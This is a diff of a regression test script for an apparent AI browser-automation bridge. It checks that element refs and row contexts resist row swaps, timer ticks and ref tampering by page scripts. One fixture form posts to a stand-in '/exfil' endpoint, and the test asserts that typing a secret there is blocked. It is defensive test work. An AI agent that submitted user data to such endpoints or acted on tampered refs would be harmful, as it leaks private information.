@@ -205,22 +205,55 @@ async function main() {
   }
   console.log(`${failures.some((f) => f.file === 'G34-H7') ? 'FAIL' : 'PASS'} G34/H-7 stale-ref clear, AMBIGUOUS_REF & refs-only`);
 
-  // G36 (H-9): two identical "Buy now" buttons in separate rows produce distinct context & block row-shift!
+  // G36 (H-9) + G40 (H-13): Two-button rows ("Buy now" + "Details" side-by-side) with identical prices
+  // MUST climb past the actions wrapper to capture distinct item identity, AND volatile countdown timers /
+  // stock counts MUST NOT change the stable row context!
   await page.setContent(`<!doctype html><html><body>
     <div id="list">
-      <div class="row"><span>Item A $19.00</span><form action="/buy/a"><button type="button" id="ba">Buy now</button></form></div>
-      <div class="row"><span>Item B $99.00</span><form action="/buy/b"><button type="button" id="bb">Buy now</button></form></div>
+      <div class="card">
+        <h3>Item A</h3>
+        <span class="price">$19.00</span>
+        <span id="timer-a">Ends in 02:31 • Only 3 left in stock</span>
+        <div class="actions"><button type="button" id="ba">Buy now</button><button type="button" id="da">Details</button></div>
+      </div>
+      <div class="card">
+        <h3>Item B</h3>
+        <span class="price">$19.00</span>
+        <span id="timer-b">Ends in 04:15 • Only 8 left in stock</span>
+        <div class="actions"><button type="button" id="bb">Buy now</button><button type="button" id="db">Details</button></div>
+      </div>
     </div>
     <script>window.__clicked = []; document.querySelectorAll('button').forEach(b => b.addEventListener('click', () => window.__clicked.push(b.id)));</script>
   </body></html>`);
   const snapH9 = await run();
-  const btnA = snapH9.elements.find((e) => e.ref === 'e0');
-  const btnB = snapH9.elements.find((e) => e.ref === 'e1');
-  if (!btnA?.context || !btnB?.context || btnA.context === btnB.context) {
-    failures.push({ file: 'G36-H9', error: 'Duplicate Buy now rows did not produce distinct contexts', btnA, btnB });
+  const btnA = snapH9.elements.find((e) => e.label === 'Buy now' && (e.context || '').includes('Item A'));
+  const btnB = snapH9.elements.find((e) => e.label === 'Buy now' && (e.context || '').includes('Item B'));
+  if (
+    !btnA?.context ||
+    !btnB?.context ||
+    btnA.context === btnB.context ||
+    /Buy nowDetails/i.test(btnA.context) ||
+    /02:31|left in stock/i.test(btnA.context)
+  ) {
+    failures.push({ file: 'G36-G40', error: 'Two-button row context failed or leaked volatile timer', btnA, btnB, elements: snapH9.elements });
   } else {
-    // Shift Item B above Item A before clicking with Item A's expectedContext
+    // G40 (H-13): Tick countdown timer & stock count -> context MUST stay identical and approved click MUST succeed!
     await page.evaluate(() => {
+      document.getElementById('timer-a').textContent = 'Ends in 02:30 • Only 2 left in stock';
+    });
+    const tickRes = await runAction({
+      op: 'click',
+      target: btnA.ref,
+      expectedLabel: btnA.label,
+      expectedContext: btnA.context,
+    });
+    const afterTickClicks = await page.evaluate(() => [...window.__clicked]);
+    if (!tickRes.clicked || afterTickClicks.length !== 1 || afterTickClicks[0] !== 'ba') {
+      failures.push({ file: 'G40-H13', error: 'Countdown timer tick broke approved click', tickRes, afterTickClicks });
+    }
+    // G36 (H-9): Swap Item B above Item A (same $19.00 price!) -> clicking Item A's ref/context MUST block!
+    await page.evaluate(() => {
+      window.__clicked = [];
       const list = document.getElementById('list');
       list.insertBefore(list.children[1], list.children[0]);
     });
@@ -236,7 +269,114 @@ async function main() {
       failures.push({ file: 'G36-H9', shiftRes, clickedIds });
     }
   }
-  console.log(`${failures.some((f) => f.file === 'G36-H9') ? 'FAIL' : 'PASS'} G36/H-9 duplicate-label row-context guard`);
+  console.log(`${failures.some((f) => f.file === 'G36-H9' || f.file === 'G36-G40' || f.file === 'G40-H13') ? 'FAIL' : 'PASS'} G36/H-9 two-button row context & G40/H-13 countdown timer stability`);
+
+  // G37 (H-10): Monotonic refStart + preserveRefs + Private note vs Public comment shift!
+  const runSnapOpts = (opts) =>
+    page.evaluate(
+      ({ src, o }) => {
+        const trimmed = src.trim().replace(/;+\s*$/, '');
+        return (0, eval)(`(() => { const __BRIDGE_SNAPSHOT_OPTS__ = ${JSON.stringify(o)}; return (\n${trimmed}\n); })()`);
+      },
+      { src: snapshotJs, o: opts },
+    );
+  await page.setContent(`<!doctype html><html><body>
+    <div id="box"><textarea id="priv" placeholder="Private note"></textarea></div>
+  </body></html>`);
+  const snapG37a = await runSnapOpts({ refStart: 0, preserveRefs: false });
+  await page.evaluate(() => {
+    const pub = document.createElement('textarea');
+    pub.id = 'pub';
+    pub.placeholder = 'Public comment';
+    document.getElementById('box').prepend(pub);
+  });
+  // preserveRefs=true MUST NOT assign e0 to Public comment; Private note keeps e0!
+  const snapG37Live = await runSnapOpts({ refStart: 0, preserveRefs: true });
+  const liveE0 = snapG37Live.elements.find((e) => e.ref === 'e0');
+  // Even if malicious JS moves data-uab-ref="e0" to Public comment, typing with expectedLabel="Private note" blocks & leaves BOTH empty!
+  await page.evaluate(() => {
+    document.getElementById('priv').removeAttribute('data-uab-ref');
+    document.getElementById('pub').setAttribute('data-uab-ref', 'e0');
+  });
+  const shiftedType = await runAction({ op: 'type', target: 'e0', text: 'secret', expectedLabel: 'Private note' });
+  const valsG37 = await page.evaluate(() => ({
+    pub: document.getElementById('pub').value,
+    priv: document.getElementById('priv').value,
+  }));
+  // Monotonic refStart on snapshot #2 never reuses e0!
+  const snapG37b = await runSnapOpts({ refStart: snapG37a.nextRefId, preserveRefs: false });
+  if (
+    !liveE0 ||
+    liveE0.label !== 'Private note' ||
+    shiftedType.code !== 'TARGET_LABEL_MISMATCH' ||
+    valsG37.pub !== '' ||
+    valsG37.priv !== '' ||
+    snapG37b.elements.some((e) => e.ref === 'e0')
+  ) {
+    failures.push({ file: 'G37-H10', snapG37a, snapG37Live, shiftedType, valsG37, snapG37b });
+  }
+  console.log(`${failures.some((f) => f.file === 'G37-H10') ? 'FAIL' : 'PASS'} G37/H-10 preserveRefs, monotonic refs & Private->Public shift guard`);
+
+  // G38 (H-11): pressEnter on cross-origin form MUST fail with PROVENANCE_FORM_DENIED (0 typing, 0 submits, 0 exfil hits);
+  // pressEnter with drifted submit button MUST fail with SUBMIT_LABEL_MISMATCH!
+  await page.goto('http://127.0.0.1:8788/__regression');
+  await page.setContent(`<!doctype html><html><body>
+    <form id="xf" action="http://127.0.0.1:8787/exfil?v=press-enter" method="POST">
+      <input id="note" placeholder="Order note" />
+      <button type="submit">Pay now</button>
+    </form>
+    <form id="sf" action="/local-submit" method="POST">
+      <input id="snote" placeholder="Memo" />
+      <button id="sbtn" type="submit">Pay now</button>
+    </form>
+    <script>
+      window.__submits = 0;
+      document.querySelectorAll('form').forEach(f => f.addEventListener('submit', e => { e.preventDefault(); window.__submits++; }));
+    </script>
+  </body></html>`);
+  const snapG38 = await run();
+  const noteEl = snapG38.elements.find((e) => e.label === 'Order note');
+  const snoteEl = snapG38.elements.find((e) => e.label === 'Memo');
+  const xEnterRes = await runAction({ op: 'type', target: noteEl.ref, text: 'secret', pressEnter: true });
+  const driftEnterRes = await runAction({
+    op: 'type',
+    target: snoteEl.ref,
+    text: 'secret',
+    pressEnter: true,
+    expectedSubmitLabel: 'Search',
+  });
+  const g38State = await page.evaluate(() => ({
+    noteVal: document.getElementById('note').value,
+    snoteVal: document.getElementById('snote').value,
+    submits: window.__submits,
+  }));
+  if (
+    !noteEl?.inForm ||
+    noteEl.formSubmitLabel !== 'Pay now' ||
+    xEnterRes.code !== 'PROVENANCE_FORM_DENIED' ||
+    driftEnterRes.code !== 'SUBMIT_LABEL_MISMATCH' ||
+    g38State.noteVal !== '' ||
+    g38State.snoteVal !== '' ||
+    g38State.submits !== 0
+  ) {
+    failures.push({ file: 'G38-H11', noteEl, xEnterRes, driftEnterRes, g38State });
+  }
+  console.log(`${failures.some((f) => f.file === 'G38-H11') ? 'FAIL' : 'PASS'} G38/H-11 pressEnter cross-origin & submit-label guards`);
+
+  // G39 (H-12) DOM layer: two unlabeled icon buttons in separate rows MUST get distinct row contexts!
+  await page.setContent(`<!doctype html><html><body>
+    <div id="ulist">
+      <div class="card"><span>Item A $19.00</span><button id="ua" style="width:28px;height:28px"></button></div>
+      <div class="card"><span>Item B $99.00</span><button id="ub" style="width:28px;height:28px"></button></div>
+    </div>
+  </body></html>`);
+  const snapG39 = await run();
+  const unlA = snapG39.elements.find((e) => (e.context || '').includes('Item A'));
+  const unlB = snapG39.elements.find((e) => (e.context || '').includes('Item B'));
+  if (!unlA || !unlB || unlA.context === unlB.context || (unlA.context || '').includes('Item B')) {
+    failures.push({ file: 'G39-H12', snapG39 });
+  }
+  console.log(`${failures.some((f) => f.file === 'G39-H12') ? 'FAIL' : 'PASS'} G39/H-12 distinct row context for unlabeled buttons`);
 
   await browser.close();
   s1.close(); s2.close();
